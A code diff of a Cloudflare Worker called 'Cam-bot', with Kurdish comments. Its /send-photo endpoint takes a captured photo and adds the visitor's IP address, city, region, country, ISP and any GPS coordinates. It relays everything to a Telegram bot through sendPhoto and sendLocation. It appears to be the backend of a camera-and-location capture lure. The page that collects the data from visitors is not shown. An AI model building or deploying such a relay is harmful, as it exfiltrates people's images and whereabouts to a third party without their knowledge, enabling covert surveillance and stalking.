@@ -2,72 +2,114 @@ export default {
   async fetch(request, env) {
     const url = new URL(request.url);
 
-    const corsHeaders = {
-      "Access-Control-Allow-Origin": "*",
-      "Access-Control-Allow-Methods": "GET, POST, OPTIONS",
-      "Access-Control-Allow-Headers": "Content-Type",
-    };
+    // ئەگەر داواکاری POST /send-photo بوو
+    if (request.method === "POST" && url.pathname === "/send-photo") {
+      try {
+        const token = env.TELEGRAM_BOT_TOKEN;
+        const chatId = env.TELEGRAM_CHAT_ID;
 
-    if (request.method === "OPTIONS") {
-      return new Response(null, { status: 204, headers: corsHeaders });
+        if (!token || !chatId) {
+          return jsonResponse(
+            { ok: false, error: "Missing TELEGRAM_BOT_TOKEN or TELEGRAM_CHAT_ID" },
+            500
+          );
+        }
+
+        const incomingForm = await request.formData();
+        const photo = incomingForm.get("photo");
+
+        if (!photo || typeof photo === "string") {
+          return jsonResponse({ ok: false, error: "Missing photo file" }, 400);
+        }
+
+        // زانیاریی ناونیشان و تۆڕ لە Cloudflare
+        const cf = request.cf || {};
+        const ip = request.headers.get("CF-Connecting-IP") || "unknown";
+        const area =
+          [cf.city, cf.region, cf.country].filter(Boolean).join(", ") || "Unknown";
+        const isp = cf.asOrganization || "Unknown ISP";
+
+        const userCaption = String(incomingForm.get("caption") || "").trim();
+        const finalCaption = [
+          userCaption,
+          `Area: ${area}`,
+          `ISP: ${isp}`,
+          `IP: ${ip}`,
+        ]
+          .filter(Boolean)
+          .join("\n")
+          .slice(0, 1024);
+
+        // دروستکردنی FormData بۆ Telegram sendPhoto
+        const tgForm = new FormData();
+        tgForm.append("chat_id", String(chatId).trim());
+        tgForm.append("photo", photo, photo.name || "capture.jpg");
+        tgForm.append("caption", finalCaption);
+
+        const tgRes = await fetch(
+          `https://api.telegram.org/bot${String(token).trim()}/sendPhoto`,
+          {
+            method: "POST",
+            body: tgForm,
+          }
+        );
+
+        const tgText = await tgRes.text();
+        if (!tgRes.ok) {
+          return jsonResponse(
+            { ok: false, status: tgRes.status, telegram: tgText },
+            502
+          );
+        }
+
+        // ئەگەر GPS (lat و lng) هەبوو، پینی نەخشەش بنێرە
+        const lat = incomingForm.get("lat");
+        const lng = incomingForm.get("lng");
+
+        if (lat && lng && !Number.isNaN(Number(lat)) && !Number.isNaN(Number(lng))) {
+          await fetch(
+            `https://api.telegram.org/bot${String(token).trim()}/sendLocation`,
+            {
+              method: "POST",
+              headers: { "Content-Type": "application/json" },
+              body: JSON.stringify({
+                chat_id: String(chatId).trim(),
+                latitude: Number(lat),
+                longitude: Number(lng),
+              }),
+            }
+          );
+        }
+
+        return jsonResponse({ ok: true, telegram: safeJson(tgText) }, 200);
+      } catch (err) {
+        return jsonResponse(
+          { ok: false, error: err?.message || "Worker error" },
+          500
+        );
+      }
     }
 
-    if (url.pathname === "/send-photo" && request.method === "POST") {
-      const token = env.TELEGRAM_BOT_TOKEN;
-      const chatId = env.TELEGRAM_CHAT_ID;
-
-      if (!token || !chatId) {
-        return new Response(
-          JSON.stringify({
-            ok: false,
-            error: "Missing TELEGRAM_BOT_TOKEN or TELEGRAM_CHAT_ID",
-          }),
-          { status: 500, headers: { ...corsHeaders, "Content-Type": "application/json" } }
-        );
-      }
-
-      const incomingForm = await request.formData();
-      const photo = incomingForm.get("photo");
-      const caption = incomingForm.get("caption");
-
-      if (!photo) {
-        return new Response(
-          JSON.stringify({ ok: false, error: "No photo provided" }),
-          { status: 400, headers: { ...corsHeaders, "Content-Type": "application/json" } }
-        );
-      }
-
-      const tgForm = new FormData();
-      tgForm.append("chat_id", String(chatId).trim());
-      tgForm.append("photo", photo, "capture.jpg");
-      if (caption) {
-        tgForm.append("caption", String(caption));
-      }
-
-      const tgRes = await fetch(
-        `https://api.telegram.org/bot${String(token).trim()}/sendPhoto`,
-        { method: "POST", body: tgForm }
-      );
-      const tgText = await tgRes.text();
-
-      if (!tgRes.ok) {
-        console.error("Telegram sendPhoto failed:", tgRes.status, tgText);
-        return new Response(
-          JSON.stringify({
-            ok: false,
-            status: tgRes.status,
-            telegram: tgText,
-          }),
-          { status: 502, headers: { ...corsHeaders, "Content-Type": "application/json" } }
-        );
-      }
-
-      return new Response(
-        JSON.stringify({ ok: true, telegram: JSON.parse(tgText) }),
-        { status: 200, headers: { ...corsHeaders, "Content-Type": "application/json" } }
-      );
+    // ئەگەر Assets بەسترابووەوە، فایلە ستاتیکەکان (index.html) بگەڕێنەوە
+    if (env.ASSETS && typeof env.ASSETS.fetch === "function") {
+      return env.ASSETS.fetch(request);
     }
 
-    return new Response("Not found", { status: 404, headers: corsHeaders });
+    return new Response("Cam-bot worker is running.", { status: 200 });
   },
 };
+
+function jsonResponse(data, status = 200) {
+  return new Response(JSON.stringify(data), {
+    status,
+    headers: { "Content-Type": "application/json; charset=utf-8" },
+  });
+}
+
+function safeJson(text) {
+  try {
+    return JSON.parse(text);
+  } catch {
+    return text;
+  }
+}
